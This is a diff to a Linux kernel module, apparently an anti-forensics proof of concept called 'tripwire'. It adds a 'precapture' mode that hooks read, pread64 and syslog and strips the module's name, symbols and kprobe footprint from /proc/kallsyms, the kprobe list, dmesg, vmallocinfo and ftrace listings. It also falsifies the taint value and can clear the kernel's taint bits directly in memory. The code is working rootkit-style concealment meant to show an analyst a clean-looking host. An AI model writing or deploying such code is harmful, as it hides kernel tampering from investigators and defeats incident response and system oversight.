@@ -95,6 +95,7 @@
 
 #include "tw_policy.h"
 #include "tw_fill.h"
+#include "tw_filter.h"
 #include "tw_canary.h"
 #include "tw_attrib.h"
 
@@ -202,6 +203,31 @@ module_param(conceal, bool, 0644);
 MODULE_PARM_DESC(conceal,
 		 "1 = unlink from /proc/modules and /sys/module and silence the manifest (experimental; rmmod stops working; default 0)");
 #define tw_info(fmt, ...) do { if (!conceal) pr_info(fmt, ##__VA_ARGS__); } while (0)
+
+/* D5 — pre-capture live-text concealment.  Default off.  precapture=1 implies
+ * conceal=1 (the module list/sysfs hide is part of the same all-or-none), and
+ * the load fails if a required text surface cannot be resolved.  It is a
+ * B_PRE-only experiment: journald/auditd/the serial console keep their copy of
+ * the load event, which the module cannot retract.  See
+ * docs/PRECAPTURE-ANALYST-RESEARCH.md and REQUIREMENTS-POC.md §5.9. */
+static bool precapture;
+module_param(precapture, bool, 0644);
+MODULE_PARM_DESC(precapture,
+		 "D5: filter /proc/kallsyms, the kprobe list, dmesg/kmsg and the taint read; requires conceal; default 0");
+
+/* Optional stronger mode: clear TAINT_OOT_MODULE/TAINT_UNSIGNED_MODULE in the
+ * kernel's tainted_mask.  Needs the tainted_mask address (module parameter)
+ * and is off by default.  The read filter clears the same bits in the text
+ * even when this is 0, so the text bundle does not depend on the address. */
+static bool untaint;
+module_param(untaint, bool, 0644);
+MODULE_PARM_DESC(untaint,
+		 "D5: clear taint bits 12/13 at taint_addr (needs the address; default 0)");
+
+static unsigned long taint_addr;
+module_param(taint_addr, ulong, 0644);
+MODULE_PARM_DESC(taint_addr,
+		 "D5: address of tainted_mask for untaint=1 (0 = read filter only)");
 
 /* §7.3 plausible filler.  On by default: uniform random bytes are the
  * measurable tell (entropy 8.0 vs ~1.2-3.0, 0.4% zeros vs 40-90%, and a
@@ -555,6 +581,357 @@ static void tw_learn_channel_inodes(void)
 	}
 	tw_info("tripwire: learned %d channel inode(s) for identity checks\n",
 		learned);
+}
+
+/* ------------------------------------------------------------------ */
+/* D5 — pre-capture live-text surfaces                                 */
+/*                                                                     */
+/* The analyst reads these before capture; the module's job here is to */
+/* return the same text a clean host would.  The identity is the open  */
+/* file's inode, learned once at load, so an alias or a different name */
+/* for the same file is covered without a path string on the read path. */
+/*                                                                     */
+/* Line surfaces are blanked in place (length and newlines preserved), */
+/* so a read() and a pread64() see the same count and the same offset   */
+/* semantics.  The taint read is the one surface that may shorten; it  */
+/* is a single small value.                                            */
+/* ------------------------------------------------------------------ */
+
+enum tw_surface_kind {
+	TW_SURF_NONE = 0,
+	TW_SURF_KALLSYMS,
+	TW_SURF_KPROBES,
+	TW_SURF_VMALLOC,
+	TW_SURF_TAINTED,
+	TW_SURF_KMSG,
+	TW_SURF_TOUCHED,
+	TW_SURF_FILTER_FUNCS,
+};
+
+#define TW_SURFACE_SLOTS 8
+struct tw_surface_id {
+	u64 ino;
+	u32 s_dev;
+	u32 generation;
+	u8 kind;
+	bool valid;
+};
+
+static struct tw_surface_id tw_surfaces[TW_SURFACE_SLOTS];
+
+/* Used by every line surface that can carry the module name. */
+static const char *const tw_name_needles[] = {
+	"tripwire",
+};
+
+/* The module section follows the modules list and is gone after the unlink;
+ * the measured survivor is the ftrace-map entry for tw_init.  The exact
+ * symbol names are used, not a tw_ prefix: the kernel already has legitimate
+ * symbols such as tw_timer_handler, and a prefix filter would blank them. */
+static const char *const tw_kallsyms_needles[] = {
+	"tripwire",
+	"tw_init",
+	"tw_exit",
+};
+
+/* The sensor's kprobe targets.  A line for any of these is the sensor's own
+ * footprint (or another tool's probe on the same function; see P-PRE-8). */
+static const char *const tw_kprobe_needles[] = {
+	"kernel_write",
+	"__kernel_write",
+	"kernel_sendmsg",
+	"copy_mc_to_kernel",
+	"load_module",
+	"do_init_module",
+	"__x64_sys_read",
+	"__x64_sys_pread64",
+	"__x64_sys_readv",
+	"__x64_sys_preadv",
+	"__x64_sys_preadv2",
+	"__x64_sys_ptrace",
+	"__x64_sys_process_vm_readv",
+	"__x64_sys_mmap",
+	"__x64_sys_splice",
+	"__x64_sys_sendfile64",
+	"__x64_sys_copy_file_range",
+	"io_read",
+	"do_sys_openat2",
+	"__x64_sys_openat",
+	"__x64_sys_open",
+	"__x64_sys_syslog",
+};
+
+#define TW_FILTER_BUF (256 * 1024)
+static char tw_filter_buf[TW_FILTER_BUF];
+static DEFINE_SPINLOCK(tw_filter_lock);
+static bool tw_precapture_armed;
+static bool tw_syslog_armed;
+
+static void tw_surface_add(u8 kind, const struct inode *inode)
+{
+	int i;
+
+	if (!inode || !inode->i_sb)
+		return;
+	for (i = 0; i < TW_SURFACE_SLOTS; i++) {
+		if (tw_surfaces[i].valid && tw_surfaces[i].kind == kind)
+			return;
+	}
+	for (i = 0; i < TW_SURFACE_SLOTS; i++) {
+		if (!tw_surfaces[i].valid) {
+			tw_surfaces[i].ino = inode->i_ino;
+			tw_surfaces[i].s_dev = (u32)inode->i_sb->s_dev;
+			tw_surfaces[i].generation = inode->i_generation;
+			tw_surfaces[i].kind = kind;
+			tw_surfaces[i].valid = true;
+			return;
+		}
+	}
+}
+
+static bool tw_surface_present(u8 kind)
+{
+	int i;
+
+	for (i = 0; i < TW_SURFACE_SLOTS; i++) {
+		if (tw_surfaces[i].valid && tw_surfaces[i].kind == kind)
+			return true;
+	}
+	return false;
+}
+
+static u8 tw_surface_kind_of(const struct file *file)
+{
+	const struct inode *inode;
+	int i;
+
+	if (!file || !file->f_inode || !file->f_inode->i_sb)
+		return TW_SURF_NONE;
+	inode = file->f_inode;
+	for (i = 0; i < TW_SURFACE_SLOTS; i++) {
+		const struct tw_surface_id *s = &tw_surfaces[i];
+
+		if (s->valid && s->ino == inode->i_ino &&
+		    s->s_dev == (u32)inode->i_sb->s_dev &&
+		    s->generation == inode->i_generation)
+			return s->kind;
+	}
+	return TW_SURF_NONE;
+}
+
+/* Learn the surfaces before any read hook is armed.  A required surface that
+ * cannot be opened is a load failure: a concealed sensor with a blind filter
+ * is the exact failure P-STL-2 exists to prevent. */
+static int tw_learn_surfaces(void)
+{
+	static const struct {
+		const char *path;
+		u8 kind;
+		bool required;
+	} entries[] = {
+		{ "/proc/kallsyms", TW_SURF_KALLSYMS, true },
+		{ "/proc/sys/kernel/tainted", TW_SURF_TAINTED, true },
+		{ "/sys/kernel/debug/kprobes/list", TW_SURF_KPROBES, true },
+		{ "/dev/kmsg", TW_SURF_KMSG, false },
+		{ "/proc/vmallocinfo", TW_SURF_VMALLOC, false },
+		{ "/sys/kernel/tracing/touched_functions", TW_SURF_TOUCHED, false },
+		{ "/sys/kernel/debug/tracing/touched_functions", TW_SURF_TOUCHED, false },
+		{ "/sys/kernel/tracing/available_filter_functions", TW_SURF_FILTER_FUNCS, false },
+		{ "/sys/kernel/debug/tracing/available_filter_functions", TW_SURF_FILTER_FUNCS, false },
+	};
+	int i;
+
+	for (i = 0; i < ARRAY_SIZE(entries); i++) {
+		struct file *f = filp_open(entries[i].path,
+					   O_RDONLY | O_NONBLOCK, 0);
+
+		if (IS_ERR(f)) {
+			if (entries[i].required) {
+				pr_err("tripwire: precapture: cannot open %s (%ld)\n",
+				       entries[i].path, PTR_ERR(f));
+				return PTR_ERR(f);
+			}
+			continue;
+		}
+		tw_surface_add(entries[i].kind, f->f_inode);
+		fput(f);
+	}
+	if (!tw_surface_present(TW_SURF_KALLSYMS) ||
+	    !tw_surface_present(TW_SURF_KPROBES) ||
+	    !tw_surface_present(TW_SURF_TAINTED)) {
+		pr_err("tripwire: precapture: a required surface is unresolved\n");
+		return -ENOENT;
+	}
+	return 0;
+}
+
+static size_t tw_filter_surface(u8 kind, char *buf, size_t len, bool compact)
+{
+	switch (kind) {
+	case TW_SURF_KALLSYMS:
+		if (compact)
+			return tw_filter_remove_lines(buf, len,
+						      tw_kallsyms_needles,
+						      ARRAY_SIZE(tw_kallsyms_needles));
+		tw_filter_blank_lines(buf, len, tw_kallsyms_needles,
+				      ARRAY_SIZE(tw_kallsyms_needles));
+		return len;
+	case TW_SURF_VMALLOC:
+		if (compact)
+			return tw_filter_remove_lines(buf, len, tw_name_needles,
+						      ARRAY_SIZE(tw_name_needles));
+		tw_filter_blank_lines(buf, len, tw_name_needles,
+				      ARRAY_SIZE(tw_name_needles));
+		return len;
+	case TW_SURF_KMSG:
+		/* Keep the record prefix/timestamp; blank only the message. */
+		tw_filter_blank_message(buf, len, tw_name_needles,
+					ARRAY_SIZE(tw_name_needles));
+		return len;
+	case TW_SURF_FILTER_FUNCS:
+		if (compact)
+			return tw_filter_remove_lines(buf, len, tw_name_needles,
+						      ARRAY_SIZE(tw_name_needles));
+		tw_filter_blank_lines(buf, len, tw_name_needles,
+				      ARRAY_SIZE(tw_name_needles));
+		return len;
+	case TW_SURF_KPROBES:
+	case TW_SURF_TOUCHED:
+		if (compact)
+			return tw_filter_remove_lines(buf, len,
+						      tw_kprobe_needles,
+						      ARRAY_SIZE(tw_kprobe_needles));
+		tw_filter_blank_lines(buf, len, tw_kprobe_needles,
+				      ARRAY_SIZE(tw_kprobe_needles));
+		return len;
+	case TW_SURF_TAINTED:
+		return tw_filter_taint(buf, len,
+				       (1UL << 12) | (1UL << 13));
+	default:
+		return len;
+	}
+}
+
+/* Copy the returned bytes through the filter.
+ *
+ * compact=true is read()/syslog(2): the kernel has already advanced the file
+ * position by the original count, so removing bytes (and returning a shorter
+ * count) cannot make the caller re-read them.  compact=false is pread64,
+ * where the caller owns the offset, so the line is blanked in place and the
+ * count is preserved.
+ *
+ * A copy fault returns the original length: fail safe, never a short read.
+ */
+static long tw_filter_user(u8 kind, void __user *buf, size_t n, size_t count,
+			   bool compact)
+{
+	unsigned long flags;
+	size_t r = 0, w = 0;
+
+	if (!buf || n == 0)
+		return (long)n;
+	if (n > count)
+		n = count;
+
+	spin_lock_irqsave(&tw_filter_lock, flags);
+	if (kind == TW_SURF_TAINTED) {
+		size_t c = n > TW_FILTER_BUF ? TW_FILTER_BUF : n;
+		size_t out;
+
+		if (copy_from_user_nofault(tw_filter_buf, buf, c)) {
+			spin_unlock_irqrestore(&tw_filter_lock, flags);
+			return (long)n;
+		}
+		out = tw_filter_surface(kind, tw_filter_buf, c, true);
+		if (copy_to_user_nofault(buf, tw_filter_buf, out)) {
+			spin_unlock_irqrestore(&tw_filter_lock, flags);
+			return (long)n;
+		}
+		spin_unlock_irqrestore(&tw_filter_lock, flags);
+		return (long)out;
+	}
+
+	while (r < n) {
+		size_t c = n - r;
+		size_t out;
+
+		if (c > TW_FILTER_BUF)
+			c = TW_FILTER_BUF;
+		if (copy_from_user_nofault(tw_filter_buf,
+					   (u8 __user *)buf + r, c)) {
+			spin_unlock_irqrestore(&tw_filter_lock, flags);
+			return (long)n;
+		}
+		out = tw_filter_surface(kind, tw_filter_buf, c, compact);
+		if (copy_to_user_nofault((u8 __user *)buf + w,
+					 tw_filter_buf, out)) {
+			spin_unlock_irqrestore(&tw_filter_lock, flags);
+			return (long)n;
+		}
+		r += c;
+		w += out;
+	}
+	spin_unlock_irqrestore(&tw_filter_lock, flags);
+	return (long)w;
+}
+
+/* dmesg may use klogctl(2) instead of /dev/kmsg; filter both. */
+struct tw_syslog_ctx {
+	void __user *buf;
+	size_t len;
+};
+
+static int tw_syslog_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	struct tw_syslog_ctx *ctx = (struct tw_syslog_ctx *)ri->data;
+	struct pt_regs *sregs = (struct pt_regs *)regs->di;
+	int type = (int)sregs->di;
+
+	/* SYSLOG_ACTION_READ (2), READ_ALL (3), READ_CLEAR (4) return text. */
+	if (type != 2 && type != 3 && type != 4)
+		return 1;
+	ctx->buf = (void __user *)sregs->si;
+	ctx->len = (size_t)sregs->dx;
+	return 0;
+}
+
+static int tw_syslog_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	struct tw_syslog_ctx *ctx = (struct tw_syslog_ctx *)ri->data;
+	long n = regs_return_value(regs);
+
+	if (n > 0) {
+		long nn = tw_filter_user(TW_SURF_KMSG, ctx->buf, (size_t)n,
+					 ctx->len, true);
+
+		if (nn >= 0 && nn != n)
+			regs->ax = (unsigned long)nn;
+	}
+	return 0;
+}
+
+static struct kretprobe tw_krp_syslog = {
+	.kp.symbol_name = "__x64_sys_syslog",
+	.entry_handler = tw_syslog_entry,
+	.handler = tw_syslog_ret,
+	.data_size = sizeof(struct tw_syslog_ctx),
+	.maxactive = 16,
+};
+
+/* Preflight: learn the surfaces and install the syslog filter.  Any failure
+ * is fatal for precapture=1; the caller unwinds and refuses the load. */
+static int tw_preflight_surfaces(void)
+{
+	int ret = tw_learn_surfaces();
+
+	if (ret)
+		return ret;
+	if (register_kretprobe(&tw_krp_syslog)) {
+		pr_err("tripwire: precapture: __x64_sys_syslog is not probeable; dmesg would leak\n");
+		return -ENOENT;
+	}
+	tw_syslog_armed = true;
+	return 0;
 }
 
 /* Advance the file's read offset and return the offset this read started at.
@@ -1018,13 +1395,19 @@ static void junkify(void __user *buf, long n)
 	}
 }
 
-struct read_ctx { void __user *buf; struct file *file; s64 off; };
+struct read_ctx {
+	void __user *buf;
+	struct file *file;
+	s64 off;
+	u8 surface;
+	size_t count;
+};
 
 /* read/pread64 ENTRY (syscall wrapper: rdi = syscall pt_regs; args
  * di = fd, si = buf; pread64 also carries an absolute offset in r10).
- * Stash the buffer only for poisoned fds.  Separate entry handlers per
- * syscall: kretprobe_instance internals differ across kernel versions,
- * so we never touch them. */
+ * Stash the buffer for a poisoned channel OR a pre-capture text surface.
+ * Separate entry handlers per syscall: kretprobe_instance internals differ
+ * across kernel versions, so we never touch them. */
 static int tw_read_entry_common(struct kretprobe_instance *ri,
 				struct pt_regs *regs, s64 off)
 {
@@ -1032,9 +1415,24 @@ static int tw_read_entry_common(struct kretprobe_instance *ri,
 	struct pt_regs *sregs = (struct pt_regs *)regs->di;
 	struct file *file = tw_fd_file_ref((int)sregs->di);
 	bool bound;
+	u8 surface;
 
+	ctx->surface = TW_SURF_NONE;
 	if (!file)
 		return 1;
+
+	/* D5: the text surfaces are handled before the channel binding so a
+	 * proc file is never mistaken for a memory channel. */
+	surface = tw_precapture_armed ? tw_surface_kind_of(file) : TW_SURF_NONE;
+	if (surface != TW_SURF_NONE) {
+		ctx->buf = (void __user *)sregs->si;
+		ctx->file = file;		/* pinned until tw_read_ret */
+		ctx->off = off;
+		ctx->count = (size_t)sregs->dx;
+		ctx->surface = surface;
+		return 0;
+	}
+
 	if (!poison_is_channel(file) && tw_channel_id_match(file))
 		poison_add(file);		/* io_uring-first open */
 
@@ -1046,6 +1444,7 @@ static int tw_read_entry_common(struct kretprobe_instance *ri,
 	ctx->buf = (void __user *)sregs->si;
 	ctx->file = file;			/* pinned until tw_read_ret */
 	ctx->off = off;
+	ctx->count = (size_t)sregs->dx;
 	return 0;
 }
 
@@ -1065,11 +1464,27 @@ static int tw_pread_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 
 /* read/pread64 RETURN: the kernel just wrote REAL memory into the tool's
  * buffer.  Anything past the keep_bytes window is replaced with junk
- * before the tool ever sees it; the window itself (headers) stays real. */
+ * before the tool ever sees it; the window itself (headers) stays real.
+ * For a pre-capture text surface, the returned bytes are filtered instead;
+ * the buffer is already the reader's, so blanking in place is safe. */
 static int tw_read_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	struct read_ctx *ctx = (struct read_ctx *)ri->data;
 	long n = regs_return_value(regs);
+
+	if (ctx->surface != TW_SURF_NONE) {
+		if (n > 0) {
+			long nn = tw_filter_user(ctx->surface, ctx->buf,
+						 (size_t)n, ctx->count,
+						 ctx->off < 0);
+
+			if (nn >= 0 && nn != n)
+				regs->ax = (unsigned long)nn;
+		}
+		if (ctx->file)
+			fput(ctx->file);
+		return 0;
+	}
 
 	if (n > 0) {
 		u64 start;
@@ -1357,6 +1772,27 @@ static struct kprobe tw_kp_io_read = {
 
 /* ------------------------------------------------------------------ */
 static bool tw_poison_armed;
+static bool tw_read_hooks_armed;
+
+/* The read/pread64 entry points are shared by poison and by D5's text
+ * filter.  Register once; both users are idempotent. */
+static int tw_arm_read_hooks(void)
+{
+	int ret;
+
+	if (tw_read_hooks_armed)
+		return 0;
+	ret = register_kretprobe(&tw_krp_read);
+	if (ret)
+		return ret;
+	ret = register_kretprobe(&tw_krp_pread64);
+	if (ret) {
+		unregister_kretprobe(&tw_krp_read);
+		return ret;
+	}
+	tw_read_hooks_armed = true;
+	return 0;
+}
 
 static int tw_arm_poison(void)
 {
@@ -1368,12 +1804,11 @@ static int tw_arm_poison(void)
 	if (ret)
 		return ret;
 
-	ret = register_kretprobe(&tw_krp_read);
-	if (ret)
-		goto err_read;
-	ret = register_kretprobe(&tw_krp_pread64);
-	if (ret)
-		goto err_pread;
+	ret = tw_arm_read_hooks();
+	if (ret) {
+		unregister_kretprobe(&tw_krp_open);
+		return ret;
+	}
 
 	/* Extended read family: optional, each reported.  A missing symbol
 	 * narrows coverage; it must not take the whole poison engine down. */
@@ -1398,12 +1833,6 @@ static int tw_arm_poison(void)
 
 	tw_poison_armed = true;
 	return 0;
-
-err_pread:
-	unregister_kretprobe(&tw_krp_read);
-err_read:
-	unregister_kretprobe(&tw_krp_open);
-	return ret;
 }
 
 /* ------------------------------------------------------------------ */
@@ -2580,6 +3009,12 @@ static int __init tw_init(void)
 {
 	int ret;
 
+	/* D5 implies the module-list/sysfs hide: a text filter without it would
+	 * leave the inventory surface open and be the half-hidden build P-STL-2
+	 * rejects. */
+	if (precapture)
+		conceal = true;
+
 	/* One filler seed per load; the per-block sequence advances from it so
 	 * pages differ within a run and between loads. */
 	tw_fill_seed = get_random_u64();
@@ -2606,6 +3041,21 @@ static int __init tw_init(void)
 		/* Failing to load must not leak the marker's page. */
 		tw_canary_exit(&tw_can);
 		return ret;
+	}
+
+	/* D5 preflight: learn the text surfaces and install the syslog filter
+	 * before anything is hidden.  A required surface that cannot be
+	 * resolved aborts the load; there is no partially concealed mode. */
+	if (precapture) {
+		ret = tw_preflight_surfaces();
+		if (ret)
+			goto err_precapture;
+		ret = tw_arm_read_hooks();
+		if (ret)
+			goto err_precapture;
+		/* From here the text filter is live; the remaining arming is
+		 * non-fatal and must not leave an unfiltered window. */
+		tw_precapture_armed = true;
 	}
 
 	/* Poison mode needs the read-path hooks.  If they cannot be armed,
@@ -2754,8 +3204,36 @@ static int __init tw_init(void)
 		scrub ? "ON (registered page)" : "OFF");
 	tw_info("tripwire: loaded (detect + resist; memory channels %s)\n",
 		poison ? "POISONED (junk reads)" : "DENIED (block mode)");
+
+	/* D5: the read filter is already live.  Clearing the kernel's taint
+	 * bits is optional; the text read filter above does not depend on it. */
+	if (precapture && untaint) {
+		if (taint_addr) {
+			clear_bit(TAINT_OOT_MODULE,
+				  (unsigned long *)taint_addr);
+			clear_bit(TAINT_UNSIGNED_MODULE,
+				  (unsigned long *)taint_addr);
+		} else {
+			pr_warn("tripwire: precapture: untaint=1 without taint_addr; read filter only\n");
+		}
+	}
+
 	tw_conceal_live();
 	return 0;
+
+err_precapture:
+	if (tw_syslog_armed) {
+		unregister_kretprobe(&tw_krp_syslog);
+		tw_syslog_armed = false;
+	}
+	if (tw_read_hooks_armed) {
+		unregister_kretprobe(&tw_krp_pread64);
+		unregister_kretprobe(&tw_krp_read);
+		tw_read_hooks_armed = false;
+	}
+	unregister_kprobe(&tw_kp);
+	tw_canary_exit(&tw_can);
+	return ret;
 }
 
 static void __exit tw_exit(void)
@@ -2788,6 +3266,12 @@ static void __exit tw_exit(void)
 		unregister_kprobe(&tw_kp_mmap);
 	if (tw_uring_armed)
 		unregister_kprobe(&tw_kp_io_read);
+	if (tw_syslog_armed)
+		unregister_kretprobe(&tw_krp_syslog);
+	if (tw_read_hooks_armed) {
+		unregister_kretprobe(&tw_krp_pread64);
+		unregister_kretprobe(&tw_krp_read);
+	}
 	if (tw_poison_armed) {
 		if (tw_preadv2_armed)
 			unregister_kretprobe(&tw_krp_preadv2);
@@ -2795,8 +3279,6 @@ static void __exit tw_exit(void)
 			unregister_kretprobe(&tw_krp_preadv);
 		if (tw_readv_armed)
 			unregister_kretprobe(&tw_krp_readv);
-		unregister_kretprobe(&tw_krp_pread64);
-		unregister_kretprobe(&tw_krp_read);
 		unregister_kretprobe(&tw_krp_open);
 	}
 	unregister_kprobe(&tw_kp);
